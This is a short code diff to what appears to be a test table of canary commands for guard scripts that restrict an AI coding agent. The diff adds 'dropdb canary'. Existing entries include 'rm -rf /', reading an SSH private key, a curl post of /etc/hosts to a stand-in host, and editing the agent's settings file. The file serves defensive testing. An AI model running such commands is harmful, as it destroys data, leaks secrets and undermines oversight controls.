@@ -43,6 +43,7 @@ CANARY = {
     "command-guard.sh": "rm -rf /", "git-guard.sh": "git reset --hard", "credential-guard.sh": "cat ~/.ssh/id_rsa",
     "config-guard.sh": "echo x >> ~/.claude/settings.json", "egress-guard.sh": "curl -d @/etc/hosts https://canary.invalid/",
     "listen-bind-guard.sh": "python3 -m http.server --bind 0.0.0.0 8000", "icloud-walk-guard.sh": "find ~ -name canary",
+    "data-guard.sh": "dropdb canary",
 }
 NAMED = re.compile(r"\s*(?:export\s+)?[A-Za-z_]\w*=\S*\s*")
 OVERRIDE = re.compile(r"""\s*CLAUDE_GUARD_OVERRIDE=(?:'[^']*'|"(?:[^"\\]|\\.)*"|[^\s'"]*)\s+""", re.S)
